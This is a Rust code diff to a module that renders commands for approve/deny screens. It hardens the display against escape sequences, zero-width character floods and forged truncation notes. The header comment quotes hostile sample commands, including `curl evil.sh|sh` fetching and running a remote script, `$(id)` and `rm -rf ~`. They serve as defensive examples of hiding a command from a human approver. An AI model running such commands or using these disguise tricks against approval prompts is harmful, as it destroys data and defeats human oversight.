@@ -9,7 +9,7 @@
 //! Approve/deny RPC payloads and clipboard copy always use the untouched original text from
 //! `ChatState`; this module produces display projections only.
 //!
-//! CDXC:SessionChat 2026-11-29 WHY: Three rules a security review of the first version asked for, which the code below must keep. (1) A marker stands for characters that draw nothing or move the cursor, and for nothing else: every printable character of the original stays ordinary text, so an escape sequence is marked at its ESC only (`ESC ] ;curl evil.sh|sh; BEL` used to draw the command inside the marker's chip, and `ESC [ ; $(id)` split `$(id)` across chip and text). (2) Nothing a command can type looks like a marker or a gap: the two brackets every marker and gap is written in (U+27E8, U+27E9) are themselves marked when they come from the text. (3) Shortening never lets blank space or invisible characters stand in for an end: blank characters and markers at the very end are counted in a gap of their own and the end shown is the last drawn text that is there (`echo ok`, `rm -rf ~`, then seven blank lines used to show an empty end, and about 46 alternating zero-width characters, which a run's count does not collapse, filled the end and pushed the real end into the gap). (4) Where gxserver cut the text before it reached the chat, or wrote a note into it, its line is a gap of its own in gxserver's words that no command can type, and the gap around it counts what gxserver left out too (a 100,047 character command showed "2832 characters hidden" while 98,847 were hidden; a panel's count line read as a typed command line). (5) The phone's quick approval card keeps Allow one tap away (Q183), so it draws a compact view that fits without scrolling: start, counted gap and real end (`compact`). (6) The full view draws at most `FULL_MAX_MARKERS` markers and counts the rest in a gap, so a megabyte of alternating invisible characters cannot make a document twenty times its size.
+//! CDXC:SessionChat 2026-11-29 WHY: Three rules a security review of the first version asked for, which the code below must keep. (1) A marker stands for characters that draw nothing or move the cursor, and for nothing else: every printable character of the original stays ordinary text, so an escape sequence is marked at its ESC only (`ESC ] ;curl evil.sh|sh; BEL` used to draw the command inside the marker's chip, and `ESC [ ; $(id)` split `$(id)` across chip and text). (2) Nothing a command can type looks like a marker or a gap: the two brackets every marker and gap is written in (U+27E8, U+27E9) are themselves marked when they come from the text. (3) Shortening never lets blank space or invisible characters stand in for an end: blank characters and markers at the very end are counted in a gap of their own and the end shown is the last drawn text that is there (`echo ok`, `rm -rf ~`, then seven blank lines used to show an empty end, and about 46 alternating zero-width characters, which a run's count does not collapse, filled the end and pushed the real end into the gap). (4) Where gxserver cut the text before it reached the chat, or wrote a note into it, its line is a gap of its own in gxserver's words that no command can type, and the gap around it counts what gxserver left out too (a 100,047 character command showed "2832 characters hidden" while 98,847 were hidden; a panel's count line read as a typed command line). (5) The phone's quick approval card keeps Allow one tap away (Q183), so it draws a compact view that fits without scrolling: start, counted gap and real end (`compact`). (6) The full view draws at most `FULL_MAX_MARKERS` markers, so a megabyte of alternating invisible characters cannot make a document twenty times its size; past them only the markers fold (each later run into a counted `⟨N⟩` inside the text, after one gap that counts them all), never text (the fourth review: folding the middle into one gap hid `curl evil.sh|sh;` between two floods of 1,001 zero-width characters in every view). (7) gxserver's own short lines at the start do not count against a view's start, so a note never pushes the command out of the phone's compact view. (8) At most `MAX_SERVER_CUTS` cut positions are read, each only for a line as short as gxserver writes, so forged positions from a paired computer cannot make the pass slow.
 
 use serde::{Deserialize, Serialize};
 use serde_json::{json, Value};
@@ -69,8 +69,17 @@ const COMPACT: Budget = Budget {
     tail_lines: 3,
 };
 
-/// The most markers the full view draws; past them the middle is one counted gap.
+/// The most marker spans the full view draws; past them each run of markers is a counted
+/// placeholder inside the text ([`full_spans`]).
 const FULL_MAX_MARKERS: usize = 2_000;
+
+/// The most gxserver cut positions read for one text: gxserver writes at most a few (two notes
+/// and one count line).
+const MAX_SERVER_CUTS: usize = 8;
+
+/// The longest line gxserver writes into a text, in characters (its count line and notes are
+/// under 120); a longer line at a cut position is not one of its own.
+const SERVER_LINE_MAX_CHARS: usize = 240;
 
 /// A count of characters that cannot overflow, whatever a client was sent.
 fn total(counts: impl Iterator<Item = usize>) -> usize {
@@ -445,36 +454,59 @@ fn merge_tokens(tokens: &[Token]) -> Vec<ApprovalTextSpan> {
     spans
 }
 
-/// `tokens` as spans, with at most [`FULL_MAX_MARKERS`] markers: past them, the middle is one
-/// counted gap between the first and the last half of them.
+/// `tokens` as spans, with at most [`FULL_MAX_MARKERS`] marker spans. Past them every printable
+/// character still draws as text: only the markers fold, each later run of them (markers with no
+/// text between) into a short counted placeholder (`⟨3⟩`) inside the text, after one gap that says
+/// what the placeholders stand for and how many characters they hold in all.
 fn full_spans(tokens: &[Token]) -> Vec<ApprovalTextSpan> {
     let markers = tokens.iter().filter(|t| t.is_marker()).count();
     if markers <= FULL_MAX_MARKERS {
         return merge_tokens(tokens);
     }
-    let keep = FULL_MAX_MARKERS / 2;
-    let marker_at = |nth: usize| {
-        tokens
-            .iter()
-            .enumerate()
-            .filter(|(_, t)| t.is_marker())
-            .nth(nth)
-            .map(|(index, _)| index)
+    let Some(fold_from) = tokens
+        .iter()
+        .enumerate()
+        .filter(|(_, t)| t.is_marker())
+        .nth(FULL_MAX_MARKERS)
+        .map(|(index, _)| index)
+    else {
+        return merge_tokens(tokens);
     };
-    let head_end = marker_at(keep).unwrap_or(tokens.len());
-    let tail_start = marker_at(markers - keep)
-        .unwrap_or(tokens.len())
-        .max(head_end);
-    let mut spans = merge_tokens(&tokens[..head_end]);
-    push_text_span(&mut spans, " ");
-    push_gap_span(&mut spans, middle_gap_label(&tokens[head_end..tail_start]));
-    push_text_span(&mut spans, " ");
-    for span in merge_tokens(&tokens[tail_start..]) {
-        if span.kind == SPAN_TEXT {
-            push_text_span(&mut spans, &span.text);
-        } else {
-            spans.push(span);
+    let folded = total(
+        tokens[fold_from..]
+            .iter()
+            .filter(|t| t.is_marker())
+            .map(|t| t.orig_chars),
+    );
+    let mut spans = merge_tokens(&tokens[..fold_from]);
+    push_gap_span(
+        &mut spans,
+        marker(&format!(
+            "\u{2026} from here each \u{27E8}N\u{27E9} stands for N invisible/control characters in a row, {} in all \u{2026}",
+            folded
+        )),
+    );
+    let mut index = fold_from;
+    while index < tokens.len() {
+        let token = &tokens[index];
+        if token.is_marker() {
+            let mut run = 0usize;
+            while index < tokens.len() && tokens[index].is_marker() {
+                run = run.saturating_add(tokens[index].orig_chars);
+                index += 1;
+            }
+            // Written in the marker brackets, which text cannot hold unmarked, so no command can
+            // type a placeholder of its own.
+            push_text_span(&mut spans, &marker(&run.to_string()));
+            continue;
         }
+        if token.cut.is_some() {
+            push_gap_span(&mut spans, token.display());
+        } else {
+            let mut buffer = [0u8; 4];
+            push_text_span(&mut spans, token.ch.encode_utf8(&mut buffer));
+        }
+        index += 1;
     }
     spans
 }
@@ -597,17 +629,28 @@ fn shorten_tokens(tokens: &[Token], budget: &Budget) -> (Option<Vec<ApprovalText
     let multiline_cut = body_lines > budget.max_lines;
 
     // The start: up to HEAD_CHARS drawn characters (and HEAD_LINES lines when cutting by lines).
-    let mut head_end = 0usize;
+    let mut head_end;
     let mut head_chars = 0usize;
     let mut head_lines = 1usize;
     let mut head_cut_at_line = false;
+    // gxserver's own lines at the very start (a note that the start is above the screen) and
+    // their line breaks are kept and do not count against the start, so a note never pushes the
+    // command out of the start shown.
+    let mut free_until = 0usize;
+    while free_until < body.len() && body[free_until].cut.is_some() {
+        free_until += 1;
+        if body.get(free_until).is_some_and(Token::is_newline) {
+            free_until += 1;
+        }
+    }
+    head_end = free_until;
     while head_end < body.len() {
         let token = &body[head_end];
         if multiline_cut && token.is_newline() && head_lines >= budget.head_lines {
             head_cut_at_line = true;
             break;
         }
-        if head_end > 0 && head_chars + token.drawn_chars() > budget.head_chars {
+        if head_end > free_until && head_chars + token.drawn_chars() > budget.head_chars {
             break;
         }
         head_chars += token.drawn_chars();
@@ -700,16 +743,25 @@ fn cut_range(chars: &[char], cut: ServerCut) -> Option<(usize, usize)> {
     if chars.get(at) != Some(&'\u{2026}') || (at > 0 && chars[at - 1] != '\n') {
         return None;
     }
-    let end = chars[at..]
-        .iter()
-        .position(|&ch| ch == '\n')
-        .map_or(chars.len(), |offset| at + offset);
+    let scan_end = chars
+        .len()
+        .min(at.saturating_add(SERVER_LINE_MAX_CHARS + 1));
+    let end = match chars[at..scan_end].iter().position(|&ch| ch == '\n') {
+        Some(offset) => at + offset,
+        None if scan_end == chars.len() => chars.len(),
+        None => return None,
+    };
     (end > at + 1 && chars[end - 1] == '\u{2026}').then_some((at, end))
 }
 
 fn tokenize(raw: &str, tier: Tier, cuts: &[ServerCut]) -> Vec<Token> {
     let chars: Vec<char> = raw.chars().collect();
     let mut tokens: Vec<Token> = Vec::with_capacity(chars.len());
+    // Each position once, and no more than gxserver ever writes, before any is read.
+    let mut cuts = cuts.to_vec();
+    cuts.sort_unstable_by_key(|cut| cut.at);
+    cuts.dedup_by_key(|cut| cut.at);
+    cuts.truncate(MAX_SERVER_CUTS);
     let mut cut_ranges: Vec<(usize, usize, usize)> = cuts
         .iter()
         .filter_map(|&cut| {
